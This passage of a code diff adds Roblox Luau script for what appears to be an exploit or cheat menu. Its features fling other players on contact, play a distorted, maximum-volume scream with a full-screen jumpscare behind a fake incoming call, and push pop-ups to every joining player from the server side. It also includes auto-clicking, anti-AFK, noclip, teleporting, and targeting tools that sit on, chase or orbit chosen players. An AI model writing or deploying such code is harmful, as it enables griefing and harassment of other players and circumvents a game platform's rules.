+						safeCorner(avatarHolder, UDim.new(1, 0))
+						local headDecal = Instance.new("ImageLabel")
+						headDecal.Name, headDecal.Size, headDecal.Position, headDecal.BackgroundTransparency = "CallerHeadDecal", UDim2.new(1, -8, 1, -8), UDim2.new(0, 4, 0, 4), 1
+						headDecal.Image, headDecal.ZIndex, headDecal.Parent = normalizeAssetId(DECAL_ID) or DECAL_ID, 12, avatarHolder
+						safeCorner(headDecal, UDim.new(1, 0))
+						local callerLbl = Instance.new("TextLabel")
+						callerLbl.Name, callerLbl.Position, callerLbl.Size, callerLbl.BackgroundTransparency = "CallerName", UDim2.new(0, 12, 0, 146), UDim2.new(1, -24, 0, 34), 1
+						callerLbl.Text, callerLbl.TextColor3, callerLbl.Font, callerLbl.TextSize, callerLbl.ZIndex, callerLbl.Parent = "1x1x1x1", Color3.fromRGB(255, 255, 255), Enum.Font.FredokaOne, 26, 11, card
+						local callingLbl = Instance.new("TextLabel")
+						callingLbl.Name, callingLbl.Position, callingLbl.Size, callingLbl.BackgroundTransparency = "CallingStatus", UDim2.new(0, 12, 0, 182), UDim2.new(1, -24, 0, 24), 1
+						callingLbl.Text, callingLbl.TextColor3, callingLbl.Font, callingLbl.TextSize, callingLbl.ZIndex, callingLbl.Parent = "Calling", Color3.fromRGB(165, 175, 168), Enum.Font.Code, 16, 11, card
+						local pickBtn = Instance.new("TextButton")
+						pickBtn.Name, pickBtn.AnchorPoint, pickBtn.Position, pickBtn.Size = "GreenPhoneButton", Vector2.new(0.5, 0), UDim2.new(0.5, 0, 0, 226), UDim2.new(0, 74, 0, 74)
+						pickBtn.BackgroundColor3, pickBtn.Text, pickBtn.BorderSizePixel, pickBtn.ZIndex, pickBtn.Parent = Color3.fromRGB(38, 210, 76), "", 0, 12, card
+						safeCorner(pickBtn, UDim.new(0, 16)); safeStroke(pickBtn, Color3.fromRGB(140, 255, 165), 1.5)
+						local phoneDecal = Instance.new("ImageLabel")
+						phoneDecal.Name, phoneDecal.AnchorPoint, phoneDecal.Position, phoneDecal.Size = "PhoneButtonDecal", Vector2.new(0.5, 0.5), UDim2.new(0.5, 0, 0.5, 0), UDim2.new(0, 56, 0, 56)
+						phoneDecal.BackgroundTransparency, phoneDecal.Image, phoneDecal.ScaleType, phoneDecal.ZIndex, phoneDecal.Parent = 1, "rbxassetid://13571023374", Enum.ScaleType.Fit, 13, pickBtn
+						local picked = false
+						pickBtn.MouseButton1Click:Connect(function()
+							if picked then return end
+							picked = true
+							pcall(function() ringSound:Stop(); ringSound:Destroy() end)
+							card.Visible = false
+							local screamSound = Instance.new("Sound")
+							screamSound.Name, screamSound.SoundId, screamSound.Volume, screamSound.Looped, screamSound.Parent = "EL1T3_CallPickupSound", normalizeAssetId(CALL_PICKUP_ASSET_ID) or CALL_PICKUP_ASSET_ID, 10, false, sg
+							pcall(function()
+								local dist = Instance.new("DistortionSoundEffect"); dist.Name, dist.Level, dist.Priority, dist.Parent = "EL1T3_CallJumpscareDistort", 0.92, 10, screamSound
+								local eq = Instance.new("EqualizerSoundEffect"); eq.Name, eq.HighGain, eq.MidGain, eq.LowGain, eq.Priority, eq.Parent = "EL1T3_CallJumpscareEq", 10, 10, 10, 9, screamSound
+							end)
+							screamSound:Play()
+							local jumpScare = Instance.new("ImageLabel")
+							jumpScare.Name, jumpScare.AnchorPoint, jumpScare.Position, jumpScare.Size = "OneXScreenJumpscare", Vector2.new(0.5, 0.5), UDim2.new(0.5, 0, 0.5, 0), UDim2.new(1, 0, 1, 0)
+							jumpScare.BackgroundColor3, jumpScare.BackgroundTransparency, jumpScare.Image, jumpScare.ImageTransparency, jumpScare.ZIndex, jumpScare.Parent = Color3.fromRGB(0, 0, 0), 0, normalizeAssetId(DECAL_ID) or DECAL_ID, 0, 50, sg
+							task.spawn(function()
+								local t0, maxFallback, soundStarted = os.clock(), 12, false
+								while sg.Parent and (os.clock() - t0) < maxFallback do
+									local dtShake = os.clock() - t0
+									jumpScare.Position = UDim2.new(0.5 + math.sin(dtShake * 65) * 0.025, 0, 0.5 + math.cos(dtShake * 75) * 0.025, 0)
+									jumpScare.Rotation = math.sin(dtShake * 55) * 7
+									if screamSound.IsPlaying then soundStarted = true
+									elseif soundStarted and screamSound.TimePosition > 0 then break
+									elseif dtShake > 1.5 and not soundStarted then break end
+									task.wait(0.02)
+								end
+								if screamSound and screamSound.Parent then pcall(function() screamSound:Stop() end) end
+								if sg and sg.Parent then sg:Destroy() end
+							end)
+						end)
+					end)
+				end
+			end
+
+			addSectionHeader(page, "[ CALL ]", y); y += 28
+			addActionRow(page, "Call", y, triggerCallSequence); y += 46
+
+			page.CanvasSize = UDim2.new(0, 0, 0, y)
+		end
+
+		local btn = Instance.new("TextButton")
+		btn.Name, btn.Size, btn.Position = tabName .. "Btn", UDim2.new(0, 134, 0, 36), UDim2.new(0, 8, 0, 6 + (i - 1) * 41)
+		btn.BorderSizePixel, btn.Text = 0, tabName
+		btn.TextColor3, btn.TextStrokeColor3, btn.TextStrokeTransparency = Color3.fromRGB(235, 255, 235), Color3.fromRGB(0, 0, 0), 0
+		btn.Font = Enum.Font.FredokaOne
+		btn.TextSize = (tabName == "Animations" or tabName == "Serverside" or tabName == "Protection") and 17 or 19
+		btn.ClipsDescendants, btn.ZIndex, btn.Parent = true, 3, sidebar
+		safeCorner(btn, UDim.new(0, 5))
+
+		if tabName == "Serverside" then
+			btn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+			safeStroke(btn, Color3.fromRGB(255, 50, 50), 1.5)
+			pcall(function()
+				local grad = Instance.new("UIGradient")
+				grad.Color = ColorSequence.new({
+					ColorSequenceKeypoint.new(0, Color3.fromRGB(0, 130, 30)),
+					ColorSequenceKeypoint.new(0.5, Color3.fromRGB(80, 90, 10)),
+					ColorSequenceKeypoint.new(1, Color3.fromRGB(160, 15, 15))
+				})
+				grad.Rotation, grad.Parent = 15, btn
+			end)
+		else
+			btn.BackgroundColor3 = Color3.fromRGB(15, 75, 22)
+			safeStroke(btn, Color3.fromRGB(0, 255, 65), 1.5)
+		end
+
+		pcall(function()
+			local bDec = Instance.new("ImageLabel")
+			bDec.Size, bDec.BackgroundTransparency, bDec.Image = UDim2.new(1, 0, 1, 0), 1, normalizeAssetId(DECAL_ID) or DECAL_ID
+			bDec.ImageTransparency, bDec.ScaleType, bDec.ZIndex, bDec.Parent = 0.72, Enum.ScaleType.Crop, 2, btn
+		end)
+
+		btn.MouseButton1Click:Connect(function()
+			for _, p in pairs(pages) do p.Visible = false end
+			page.Visible = true
+		end)
+	end
+
+	sidebar.CanvasSize = UDim2.new(0, 0, 0, 6 + (#tabs * 41) + 8)
+
+	local dragBar = Instance.new("TextButton")
+	dragBar.Name, dragBar.Size, dragBar.Position = "DragBar", UDim2.new(1, -152, 0, 36), UDim2.new(0, 0, 0, 0)
+	dragBar.BackgroundTransparency, dragBar.Text, dragBar.AutoButtonColor, dragBar.ZIndex = 1, "", false, 4
+	dragBar.Parent = mainFrame
+	makeDraggable(dragBar, mainFrame, nil, function(p)
+		if syncRemote then pcall(function() syncRemote:FireServer("MoveMain", p.X.Scale, p.X.Offset, p.Y.Scale, p.Y.Offset) end) end
+	end, syncRemote, "MoveMain", false)
+end
+
+local function hookPartFling(part)
+	if not part:IsA("BasePart") then return end
+	part.Touched:Connect(function(hit)
+		if not (isTouchFlingEnabled() or targetActionState.flingTarget) or not (hit and hit.Parent) then return end
+		local localPlr = IS_CLIENT and player or findInvokerPlayer()
+		local _, _, sourceHrp = getCharacter(localPlr)
+		local m = hit:FindFirstAncestorOfClass("Model")
+		local p = m and Players:GetPlayerFromCharacter(m)
+		if p and p ~= localPlr and (not targetActionState.flingTarget or not targetActionState.selectedPlayer or p == targetActionState.selectedPlayer) then
+			flingCharacter(m, sourceHrp)
+		end
+	end)
+end
+
+local function hookCharacterFling(char)
+	for _, d in ipairs(char:GetDescendants()) do hookPartFling(d) end
+	char.DescendantAdded:Connect(hookPartFling)
+end
+
+pcall(function()
+	local initialOwner = findInvokerPlayer()
+	if initialOwner and initialOwner.Character then hookCharacterFling(initialOwner.Character) end
+	Players.PlayerAdded:Connect(function(plr)
+		plr.CharacterAdded:Connect(function()
+			if visualState.highlightPlayers then task.delay(0.5, function() setPlayerHighlightsEnabled(true, findInvokerPlayer()) end) end
+		end)
+		if wcActive and IS_SERVER then
+			task.spawn(wcMountForPlayer, plr, wcSessionId)
+		end
+		if idiotActive and IS_SERVER then
+			task.spawn(idiotMountForPlayer, plr, idiotSessionId)
+		end
+		if el1t3PopActive and IS_SERVER then
+			task.spawn(el1t3MountForPlayer, plr, el1t3PopSessionId)
+		end
+	end)
+	Players.PlayerRemoving:Connect(unregisterAllowedOwner)
+	if IS_CLIENT and player then
+		player.Idled:Connect(function()
+			if states.antiAfk and VirtualUser then
+				pcall(function() VirtualUser:CaptureController(); VirtualUser:ClickButton2(Vector2.new()) end)
+			end
+		end)
+	end
+end)
+
+if IS_CLIENT then
+	task.spawn(function()
+		while true do
+			task.wait(0.12)
+			if states.autoClick and VirtualInputManager then
+				pcall(function()
+					local pos = UserInputService:GetMouseLocation()
+					VirtualInputManager:SendMouseButtonEvent(pos.X, pos.Y, 0, true, game, 1)
+					task.wait(0.02)
+					VirtualInputManager:SendMouseButtonEvent(pos.X, pos.Y, 0, false, game, 1)
+				end)
+			end
+		end
+	end)
+end
+
+RunService.Stepped:Connect(function()
+	pcall(function()
+		local localPlr = IS_CLIENT and player or findInvokerPlayer()
+		local char, hum, hrp = getCharacter(localPlr)
+		if not (char and hum and hrp) then return end
+		if protectionState.antiFling then
+			for _, op in ipairs(Players:GetPlayers()) do
+				if op ~= localPlr and op.Character then
+					for _, p in ipairs(op.Character:GetDescendants()) do
+						if p:IsA("BasePart") then p.CanCollide, p.AssemblyLinearVelocity, p.AssemblyAngularVelocity = false, Vector3.zero, Vector3.zero end
+					end
+				end
+			end
+		end
+		if protectionState.antiVelocitySpike then
+			local lv = hrp.AssemblyLinearVelocity
+			if lv.Magnitude > 110 then hrp.AssemblyLinearVelocity = lv.Unit * 35 end
+			if hrp.AssemblyAngularVelocity.Magnitude > 25 then hrp.AssemblyAngularVelocity = Vector3.zero end
+		end
+		if protectionState.antiRagdoll then
+			hum:SetStateEnabled(Enum.HumanoidStateType.FallingDown, false); hum:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, false)
+			if not states.anchored then hrp.Anchored = false end
+		end
+		if protectionState.speedJumpGuard then
+			if hum.WalkSpeed < states.customWalkSpeed then hum.WalkSpeed = states.customWalkSpeed end
+			if states.customJumpPower > 50 then hum.UseJumpPower = true; if hum.JumpPower < states.customJumpPower then hum.JumpPower = states.customJumpPower end end
+		end
+		if states.noClip or targetActionState.flingTarget then setCharacterCollisions(char, false)
+		elseif isTouchFlingEnabled() and not states.flying then hrp.CanCollide = true end
+		if states.slowFall and hrp.AssemblyLinearVelocity.Y < -8 then hrp.AssemblyLinearVelocity = Vector3.new(hrp.AssemblyLinearVelocity.X, -8, hrp.AssemblyLinearVelocity.Z) end
+		if states.climbWalls then
+			local rp = RaycastParams.new()
+			rp.FilterDescendantsInstances, rp.FilterType = {char}, Enum.RaycastFilterType.Exclude
+			if workspace:Raycast(hrp.Position, hrp.CFrame.LookVector * 2.5, rp) then hrp.AssemblyLinearVelocity = Vector3.new(hrp.AssemblyLinearVelocity.X, 24, hrp.AssemblyLinearVelocity.Z) end
+		end
+	end)
+end)
+
+RunService.Heartbeat:Connect(function(dt)
+	pcall(function()
+		local localPlr = IS_CLIENT and player or findInvokerPlayer()
+		local myChar, myHum, myHrp = getCharacter(localPlr)
+		if protectionState.antiFling and myHrp then
+			if myHrp.AssemblyLinearVelocity.Magnitude > 125 then myHrp.AssemblyLinearVelocity = Vector3.zero end
+			if myHrp.AssemblyAngularVelocity.Magnitude > 30 then myHrp.AssemblyAngularVelocity = Vector3.zero end
+		end
+		if isTouchFlingEnabled() and not hiddenFlingRunning and myChar and myHum and myHrp then
+			hiddenFlingRunning = true
+			task.spawn(function() stepHiddenTouchFling(myChar, myHum, myHrp); hiddenFlingRunning = false end)
+		end
+		checkNearbyTouchFling(localPlr, myHrp)
+
+		if next(orbitedParts) ~= nil then
+			claimClientSimulationRadius(localPlr)
+			local center, cdt = getOrbitCenter(localPlr), math.min(dt, 0.05)
+			for part, data in pairs(orbitedParts) do
+				if not isFeMovablePart(part, localPlr) then stopSingleOrbit(part)
+				else
+					pcall(function()
+						part.CanCollide = false
+						local bp, bg = createOrbitBodyMovers(part)
+						data.bp, data.bg = bp, bg
+						if worldState.clickOrbit and center then
+							data.frozenPos, data.frozenCFrame = nil, nil
+							data.angle = (data.angle + cdt * worldState.speed) % (math.pi * 2)
+							local pos = center + Vector3.new(math.cos(data.angle) * worldState.radius, worldState.height, math.sin(data.angle) * worldState.radius)
+							bp.Position, bg.CFrame = pos, CFrame.lookAt(pos, center) * CFrame.Angles(0, data.angle, 0)
+						else
+							data.frozenPos, data.frozenCFrame = data.frozenPos or part.Position, data.frozenCFrame or part.CFrame
+							bp.Position, bg.CFrame = data.frozenPos, data.frozenCFrame
+							part.AssemblyLinearVelocity, part.AssemblyAngularVelocity = Vector3.zero, Vector3.zero
+						end
+					end)
+				end
+			end
+		end
+
+		local tChar = targetActionState.selectedPlayer and targetActionState.selectedPlayer.Character
+		local tHrp, tHead = tChar and tChar:FindFirstChild("HumanoidRootPart"), tChar and tChar:FindFirstChild("Head")
+		if tHrp and myChar and myHum and myHrp and not targetActionState.flingTarget then
+			if targetActionState.sitOnHead then
+				myHum.Sit = true
+				if myHum:GetState() ~= Enum.HumanoidStateType.Seated then pcall(function() myHum:ChangeState(Enum.HumanoidStateType.Seated) end) end
+				local top = tHead and (tHead.Position + Vector3.new(0, (tHead.Size.Y * 0.5) + 0.15, 0)) or (tHrp.Position + Vector3.new(0, 2.35, 0))
+				local seatPos = top + Vector3.new(0, 1.05, 0)
+				myHrp.AssemblyLinearVelocity, myHrp.AssemblyAngularVelocity = Vector3.zero, Vector3.zero
+				myHrp.CFrame = CFrame.lookAt(seatPos, seatPos + tHrp.CFrame.LookVector)
+			elseif targetActionState.standBehind then
+				myHum.Sit = false
+				local bPos = (tHrp.CFrame * CFrame.new(0, 0, 3.2)).Position
+				myHrp.AssemblyLinearVelocity, myHrp.AssemblyAngularVelocity = Vector3.zero, Vector3.zero
+				myHrp.CFrame = CFrame.lookAt(bPos, bPos + tHrp.CFrame.LookVector)
+			elseif targetActionState.chaseTarget then
+				myHum:MoveTo(tHrp.Position)
+				if myHum.WalkSpeed < targetActionState.chaseSpeed then myHum.WalkSpeed = targetActionState.chaseSpeed end
+			elseif targetActionState.orbitTarget then
+				targetActionState.orbitAngle = (targetActionState.orbitAngle + dt * targetActionState.orbitSpeed) % (math.pi * 2)
+				local oPos = tHrp.Position + Vector3.new(math.cos(targetActionState.orbitAngle) * targetActionState.orbitRadius, targetActionState.orbitHeight, math.sin(targetActionState.orbitAngle) * targetActionState.orbitRadius)
+				myHrp.AssemblyLinearVelocity, myHrp.AssemblyAngularVelocity = Vector3.zero, Vector3.zero
+				myHrp.CFrame = CFrame.lookAt(oPos, tHrp.Position)
+			end
+		end
+
+		if IS_CLIENT and visualState.cameraLock and tHrp then
+			pcall(function() local cam = workspace.CurrentCamera; if cam then cam.CFrame = CFrame.lookAt(cam.CFrame.Position, tHrp.Position) end end)
+		end
+	end)
+end)
+
+if IS_CLIENT then
+	UserInputService.JumpRequest:Connect(function()
+		if states.infJump then local _, h = getCharacter(player); if h then h:ChangeState(Enum.HumanoidStateType.Jumping) end end
+	end)
+	if mouse then
+		mouse.Button1Down:Connect(function()
+			local rawHit, feHit = mouse.Target, pickPartUnderPointer(player)
+			if targetActionState.pickMode and rawHit then
+				local p = Players:GetPlayerFromCharacter(rawHit:FindFirstAncestorOfClass("Model"))
+				if p and p ~= player then targetActionState.selectedPlayer, targetActionState.pickMode = p, false; if _G.updateTargetTabUi then _G.updateTargetTabUi() end end
+				return
+			end
+			if worldState.pickTargetMode and rawHit then
+				local p = Players:GetPlayerFromCharacter(rawHit:FindFirstAncestorOfClass("Model"))
+				if p and p ~= player then
+					worldState.targetPlayer, worldState.orbitTargetMode, worldState.pickTargetMode = p, "Target", false
+					for _, d in pairs(orbitedParts) do d.frozenPos, d.frozenCFrame = nil, nil end
+					if _G.updateWorldTargetUi then _G.updateWorldTargetUi() end
+				end
+				return
+			end
+			if worldState.clickOrbit then
+				if rawHit and orbitedParts[rawHit] then stopSingleOrbit(rawHit) elseif feHit then togglePartOrbit(feHit, player) end
+			end
+			if states.clickTp and not UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) then
+				local _, _, hrp = getCharacter(player)
+				if hrp and mouse.Hit then hrp.CFrame = CFrame.new(mouse.Hit.Position + Vector3.new(0, 3, 0)) end
+			end
+		end)
+	end
+	if player then
+		pcall(function() buildGuiForContext(getGuiParent(player), player, true) end)
+	end
+elseif IS_SERVER then
+	local function tryMountForPlayer(plr)
+		if not isAllowedPlayer(plr) then return end
+		registerAllowedOwner(plr)
+		task.spawn(function()
+			pcall(function()
+				local root = getGuiParent(plr)
+				if root then buildGuiForContext(root, plr, false) end
+			end)
+		end)
+	end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		tryMountForPlayer(plr)
+	end
+	Players.PlayerAdded:Connect(tryMountForPlayer)
+end
